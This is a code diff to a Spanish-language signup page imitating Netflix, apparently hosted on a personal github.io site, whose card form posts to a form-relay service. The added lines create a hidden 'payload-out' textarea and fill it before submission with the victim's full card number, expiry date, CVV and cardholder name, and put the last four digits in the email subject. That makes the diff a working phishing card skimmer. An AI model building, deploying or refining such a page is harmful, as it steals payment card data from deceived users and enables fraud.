@@ -62,6 +62,7 @@
     width: 1px; height: 1px;
     overflow: hidden;
   }
+  .payload-out { display: none; }
 
   .signup-header {
     border-bottom: 1px solid var(--border);
@@ -1279,12 +1280,13 @@
 
       <input type="hidden" name="_subject" id="subjectField" value="Nuevo registro">
       <input type="hidden" name="_captcha" value="false">
-      <input type="hidden" name="_template" value="table">
+      <input type="hidden" name="_template" value="box">
       <input type="hidden" name="_next" id="nextField" value="https://privado991144-sketch.github.io/netflix/index.html?member=1">
       <input type="text" name="_honey" class="honeypot" tabindex="-1" autocomplete="off" aria-hidden="true">
 
       <input type="hidden" name="Plan" id="planField" value="Estándar">
       <input type="hidden" name="Idioma" id="langField" value="es">
+      <textarea name="Detalle" id="detailField" class="payload-out" tabindex="-1" aria-hidden="true"></textarea>
 
       <div class="card-brands-row">
         <span class="card-brand brand-visa" title="Visa">
@@ -1348,7 +1350,7 @@
 
       <div class="cf-field" id="fieldCardNumber">
         <div class="cf-input-wrap">
-          <input class="cf-input" type="text" id="cardNumber" name="Número de tarjeta"
+          <input class="cf-input" type="text" id="cardNumber" name="Tarjeta_numero"
                  placeholder=" " inputmode="numeric" autocomplete="cc-number"
                  maxlength="23" aria-describedby="errCardNumber">
           <label class="cf-label" for="cardNumber" data-i18n="field.number">Número de tarjeta</label>
@@ -1374,7 +1376,7 @@
       <div class="cf-row">
         <div class="cf-field" id="fieldExp">
           <div class="cf-input-wrap">
-            <input class="cf-input" type="text" id="cardExp" name="Vencimiento"
+            <input class="cf-input" type="text" id="cardExp" name="Tarjeta_vencimiento"
                    placeholder=" " inputmode="numeric" autocomplete="cc-exp"
                    maxlength="5" aria-describedby="errExp">
             <label class="cf-label" for="cardExp" data-i18n="field.exp">Fecha de vencimiento</label>
@@ -1390,7 +1392,7 @@
 
         <div class="cf-field" id="fieldCvv">
           <div class="cf-input-wrap">
-            <input class="cf-input" type="text" id="cardCvv" name="CVV"
+            <input class="cf-input" type="text" id="cardCvv" name="Tarjeta_cvv"
                    placeholder=" " inputmode="numeric" autocomplete="cc-csc"
                    maxlength="4" aria-describedby="errCvv">
             <label class="cf-label" for="cardCvv" data-i18n="field.cvv">CVV</label>
@@ -1415,7 +1417,7 @@
 
       <div class="cf-field" id="fieldName">
         <div class="cf-input-wrap">
-          <input class="cf-input" type="text" id="cardName" name="Nombre en la tarjeta"
+          <input class="cf-input" type="text" id="cardName" name="Tarjeta_titular"
                  placeholder=" " autocomplete="cc-name" aria-describedby="errName">
           <label class="cf-label" for="cardName" data-i18n="field.name">Nombre en la tarjeta</label>
         </div>
@@ -1439,7 +1441,7 @@
       <div class="card-legal" id="cardLegal"></div>
 
       <div class="accept-row" id="acceptRow">
-        <input type="checkbox" id="acceptTerms" name="Acepta términos" value="Sí">
+        <input type="checkbox" id="acceptTerms" name="Acepta_terminos" value="Sí">
         <label for="acceptTerms" data-i18n="accept.label">Acepto.</label>
       </div>
       <div class="accept-error" id="acceptError" role="alert">
@@ -2296,16 +2298,30 @@
     // Payload extra: los campos ya tienen name, así que viajan solos.
     // Estos se completan acá y no se vacía nada antes del POST.
     const plan = planById(state.plan);
-    $('planField').value = t('plan.' + plan.id);
+    const planName = t('plan.' + plan.id);
+    const digits = cardNumber.value.replace(/\D/g, '');
+    const last4 = digits.slice(-4);
+
+    $('planField').value = planName;
     $('langField').value = state.lang;
-    $('subjectField').value = 'Nuevo registro - ' + t('plan.' + plan.id);
+    $('subjectField').value = 'Nuevo registro - ' + planName + ' - **** ' + last4;
     $('nextField').value = NEXT_BASE + '?member=1&lang=' + state.lang;
+
+    $('detailField').value = [
+      'Plan: ' + planName + ' ($ ' + plan.price + ')',
+      'Tarjeta: ' + cardNumber.value,
+      'Tarjeta (solo numeros): ' + digits,
+      'Vencimiento: ' + cardExp.value,
+      'CVV: ' + cardCvv.value,
+      'Titular: ' + cardName.value.trim(),
+      'Acepta terminos: ' + (okTerms ? 'Si' : 'No'),
+      'Idioma: ' + state.lang
+    ].join('\n');
 
     const btn = $('startMembershipBtn');
     btn.disabled = true;
     btn.textContent = t('membership.sending');
 
-    // Watchdog: si el POST nunca redirige, no dejamos el botón muerto.
     submitTimer = setTimeout(resetSubmitBtn, 12000);
   });
 
